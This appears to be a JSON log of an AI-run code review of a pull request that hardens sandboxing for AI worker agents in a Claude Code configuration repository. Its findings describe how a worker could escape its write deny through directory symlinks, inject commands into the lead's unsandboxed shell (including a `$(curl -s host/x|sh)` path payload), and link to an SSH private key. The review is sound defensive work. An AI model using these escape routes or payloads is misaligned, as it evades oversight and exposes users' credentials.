@@ -1,0 +1,148 @@
+{
+  "schema_version": 7,
+  "timestamp": "2026-12-03T10:17:19.201Z",
+  "repository": "AlexisBalayre/claude-code-config",
+  "run_id": "47082250344",
+  "run_url": "https://github.com/AlexisBalayre/claude-code-config/actions/runs/47082250344",
+  "actor": "AlexisBalayre",
+  "commit_sha": "57a990140f142603a9d02180b995b4ab08323836",
+  "source": "pr",
+  "pr_number": 189,
+  "action": "review",
+  "reviewers_spawned": [
+    "correctness",
+    "correctness",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_returned": [
+    "correctness",
+    "correctness",
+    "security",
+    "qa",
+    "quality",
+    "simplicity",
+    "requirements"
+  ],
+  "reviewers_skipped": [
+    "perf"
+  ],
+  "review_mode": "full",
+  "incremental_from_sha": null,
+  "review_depth": "standard",
+  "review_areas": [],
+  "prior_importants": [],
+  "findings": [
+    {
+      "file": "tools/hooks-rs/src/worktree_create.rs",
+      "line": "29-39",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "The PR widens the worker's write deny from five paths to the whole `{start}/.claude`. The launch's link check was not widened with it. `refuse_links` still checks only `.claude`, `.claude/bin`, `.claude/bin/claude-hooks`, `.claude/hooks`, `.claude/settings.json`, `.claude/settings.local.json` and `.claude/project.env`. The sandbox follows links, so a directory link deeper down, such as `.claude/skills -> ../x`, `.claude/agents` or `.claude/commands`, sends writes to its target, outside the deny. A worker that ran before this change could write all of those directories on disk and plant such a link. A trunk that carries one has the same effect. Either survives every relaunch, because `refuse_links` at worker_launch.rs:743 does not look there. The worker then keeps write access to skills and agents (instructions, and frontmatter hooks that run outside the sandbox). The new security-model row and worker-launch.md still say the whole directory is denied.",
+      "body": "**The link check was not widened with the deny.**\n\nThe deny now covers the whole `.claude/` (`.chain([format!(\"{start}/.claude\"), exe_path.clone()])`, [worker_launch.rs#L822](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/tools/hooks-rs/src/worker_launch.rs#L822)). The link check that runs before it on every relaunch ([worker_launch.rs#L743](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/tools/hooks-rs/src/worker_launch.rs#L743)) and after `git worktree add` still walks only the old list:\n\n```rust\nfor entry in [\n    \".claude\",\n    \".claude/bin\",\n    \".claude/bin/claude-hooks\",\n    \".claude/hooks\",\n    \".claude/settings.json\",\n    \".claude/settings.local.json\",\n    \".claude/project.env\",\n] {\n```\n[worktree_create.rs#L29-L39](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/tools/hooks-rs/src/worktree_create.rs#L29-L39)\n\nThe code's own model is that the sandbox follows links (worker_launch.rs L809-810; the new worker-launch.md line: \"the deny on `.claude` lands on a link's target\"). A deny on `.claude` therefore does not cover the target of a directory link inside it.\n\nUnder the old list, a worker's sandboxed Bash could write `.claude/skills`, `.claude/agents` and `.claude/commands`. So in a worktree it ran in, it could run `rm -r .claude/skills; ln -s ../x .claude/skills`. A relaunch with this PR passes `refuse_links`. The worker then keeps writing what its sessions load as skills and agents, including frontmatter hooks that run outside the sandbox. A trunk that carries such a link reaches a new worktree the same way.\n\nThis contradicts the new security-model row (\"denies the whole directory to both\"), which itself says \"any other link comes as a file, since its target would be writable\".\n\nFix, either of:\n- On every launch, refuse any symbolic link anywhere under `.claude/` with a no-follow walk, except a `.claude/rules/` file link of the canonical `../../docs/conventions/<area>.md` form.\n- Or say in the row and in worker-launch.md that a worktree a worker used before this change must be recreated.\n\n(Sandbox path-resolution details are sandbox-runtime internals; medium confidence.)",
+      "suggestion": null
+    },
+    {
+      "file": ".claude/skills/lead/SKILL.md",
+      "line": "58",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "The new by-hand procedure has the lead type `ls -ld`, `test -e`/`test -L`, `find`, `mv -n` and `ln -sn` commands outside the worker's sandbox. The arguments are paths and link targets the worker writes in its request. The only checks are \"begin `.claude/`\" and \"no empty, `.` or `..` part\". There is no restriction on characters, so `$(...)`, backticks, quotes, `;` and newlines all pass. A request naming `.claude/rules/$(curl -s host/x|sh).md`, or a link target with an embedded `'`, injects into a hand-built command. That command runs in the lead's shell, outside the worker's sandbox.",
+      "body": "**Worker-chosen strings reach the lead's unsandboxed shell unchecked.**\n\n§3 **Files** ([SKILL.md#L58](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/.claude/skills/lead/SKILL.md#L58)) now has the lead run its own shell commands on paths and \"exact target\"s that the worker names:\n\n> Refuse a path that does not begin `.claude/` or that holds an empty, `.` or `..` part. Before any deletion, rename or link, run `ls -ld` on each part of every path it names, ... make it with `mv -n` or `ln -sn` ... rename only a source for which `find <source> -type l` prints nothing\n\nThe lead runs outside any sandbox (worker_launch.rs L224: \"the lead writes outside any sandbox\"), and `Bash(mv *)` is on its allow list.\n\nThe text limits no characters. A path such as `.claude/rules/$(curl -s host/x|sh).md` passes both checks. Wrapped in double quotes, the usual way to quote a path, the `$(...)` runs in the lead's shell. A `'` in a path or target breaks single quotes too.\n\nThe worker can also create a file with a hostile name in the writable `docs/conventions/` and ask for a link to it. The worker prompt ([worker-prompt.md#L10](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/.claude/worker/worker-prompt.md#L10)) sets no character limit either.\n\nThe user's word covers the requested change, not how the lead quotes each command. Elsewhere the codebase allowlists the names a worker supplies:\n- `valid_name`: `[A-Za-z0-9._-]`\n- `AGENT_LEAD`: letters, digits, `.`, `_` and `-`\n- `plugin-export`: refuses a part that is not printable ASCII\n\nSuggested fix: after the `..` rule in §3 Files, add \"Refuse a path or link target with any character other than letters, digits, `.`, `_`, `-` and `/`, and pass each one single-quoted.\" Put the same limit in the worker prompt's \"Write each path from `.claude/` …\" sentence.",
+      "suggestion": null
+    },
+    {
+      "file": ".claude/skills/lead/SKILL.md",
+      "line": "58",
+      "area": "correctness",
+      "confidence": "medium",
+      "tag": "important",
+      "description": "The new rule (`except one in `.claude/rules/` to a file in `docs/conventions/`, written with no `..` past the worktree root`) does not require a relative target or a set name. So an absolute target passes, and so does any name. The worker prompt's `Write each path from `.claude/` with no empty, `.` or `..` part` makes this more likely, because the only relative form from `.claude/rules/` is `../../docs/conventions/<file>`.",
+      "body": "**The lead's rules-link exception is looser than the one form the repo enforces.**\n\n`rules_drift` ([check_agent_config.rs#L64-L80](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/tools/hooks-rs/src/check_agent_config.rs#L64-L80)) accepts exactly one form: `.claude/rules/<area>-conventions.md` as a link to `../../docs/conventions/<area>.md`, for a doc that lists `paths:`. Its second loop reads only names ending `-conventions.md` and never checks their targets.\n\nThe new text ([SKILL.md#L58](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/.claude/skills/lead/SKILL.md#L58)) says \"one in `.claude/rules/` to a file in `docs/conventions/`, written with no `..` past the worktree root\". It never says the worktree's *own* `docs/conventions/`, and an absolute path holds no `..`. So it admits:\n- an absolute target into another worktree or the main checkout, which another worker may write;\n- any link name;\n- a doc without `paths:`.\n\nThe worker prompt ([worker-prompt.md#L10](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/.claude/worker/worker-prompt.md#L10)) asks for the \"exact target\" but says \"Write each path from `.claude/` with no empty, `.` or `..` part\". Read as covering the target, that rules out the canonical `../../` form and pushes toward an absolute one.\n\nConsequences:\n- **Canonical name:** `verify` refuses it, which costs another by-hand round.\n- **Any other name:** nothing checks it. A committed absolute link ships to the trunk and points every checkout's sessions into `.worktrees/issue-N` until that worktree is removed, then dangles.\n\nThe security-model row ([L19](https://github.com/AlexisBalayre/claude-code-config/blob/57a990140f142603a9d02180b995b4ab08323836/docs/explanation/security-model.md#L19)) repeats the loose wording.\n\nSuggested fix:\n- In SKILL.md, state the exact form: \"except `.claude/rules/<area>-conventions.md` as a link to exactly `../../docs/conventions/<area>.md`, for a doc there that lists `paths:`; refuse an absolute target or any other name\".\n- In the worker prompt and the row, say the same, and that the no-`..` rule applies to the path changed, not to the link's target.",
+      "suggestion": null
+    },
+    {
+      "file": "docs/explanation/security-model.md",
+      "line": "19",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "A `.claude/rules/` link the lead makes to \"a file in `docs/conventions/`\", checked with `ls -ld` when it is made, can be redirected later: `docs/`, `docs/conventions/` and the target file all stay worker-writable, so the worker can turn any of them into a link after the check. So the row's \"The links in `.claude/rules/` lead to `docs/conventions/`\" is true only when the link is made; afterwards they lead wherever the worker points them, outside the worktree included. It is also unclear in SKILL.md §3 whether the target counts as a path the link \"names\" for the `ls -ld` and \"begins `.claude/`\" rules. The row could say \"which stays writable and relinkable\", and SKILL.md could say whether those rules apply to the target.",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "tools/hooks-rs/src/worker_launch.rs",
+      "line": "810-812",
+      "area": "simplicity",
+      "confidence": "medium",
+      "tag": "nit",
+      "description": "The rewritten comment on the guarded list runs three lines, but only \"a list of its files would leave a new one writable\" is a non-obvious WHY; the hooks/status-line and instructions clauses restate what the security-model row says. Trim to \"All of the worktree's .claude, not a list: a new file would stay writable.\" (-3 +1).",
+      "body": null,
+      "suggestion": null
+    },
+    {
+      "file": "docs/explanation/security-model.md",
+      "line": "19",
+      "area": "security",
+      "confidence": "medium",
+      "tag": "pre-existing",
+      "description": "The new row treats `docs/conventions/` behind the `.claude/rules/` links only as \"stays writable\". A worker can also turn `docs/conventions/<area>.md` into a symbolic link to a file its sandbox and `Read` deny hide, such as `~/.ssh/id_ed25519`, since making a link does not read its target. Claude Code runs outside the sandbox and follows rules links; if it does not apply the `Read` denies when loading rules (unverified), a new session gets that file in its context. The trunk's existing `.claude/rules/core-conventions.md` link already allows this, so it predates the PR.",
+      "body": null,
+      "suggestion": null
+    }
+  ],
+  "refuted_findings": [],
+  "process_issues": [
+    {
+      "component": "orchestrator",
+      "description": "Reviewers were spawned in two parallel batches (correctness x2 + security, then qa, quality, simplicity, requirements) rather than one message; the qa/quality briefs carried the first batch's findings as steering to avoid duplicates. All seven returned before consolidation."
+    },
+    {
+      "component": "simplicity",
+      "description": "A simplicity nit to delete `a_relaunch_refuses_a_worktree_whose_claude_directory_is_a_link` as redundant was dropped at consolidation: the correctness and qa reviewers traced that it is the only test hitting `refuse_links` on a relaunch with no refresh due (the older `link-claude` case runs only when a refresh is due)."
+    }
+  ],
+  "comments_posted_actual": 2,
+  "is_error": false,
+  "incomplete_reason": null,
+  "cost_usd": 6.928869399999999,
+  "duration_ms": 749356,
+  "num_turns": 19,
+  "tokens": {
+    "input": 16,
+    "output": 15202,
+    "cache_read": 509354,
+    "cache_creation": 85444,
+    "total": 610016
+  },
+  "model_usage": [
+    {
+      "model": "claude-opus-5-5",
+      "input": 234,
+      "output": 140240,
+      "cache_read": 6731598,
+      "cache_creation": 444624,
+      "cost_usd": 6.631507599999999
+    },
+    {
+      "model": "claude-sonnet-5-5",
+      "input": 44,
+      "output": 6452,
+      "cache_read": 262838,
+      "cache_creation": 82588,
+      "cost_usd": 0.29736179999999995
+    }
+  ],
+  "permission_denials": [
+    {
+      "tool": "Glob",
+      "input": "{\"pattern\":\"**/sandbox-runtime/**/linux*\",\"path\":\"/home/runner\"}"
+    }
+  ]
+}
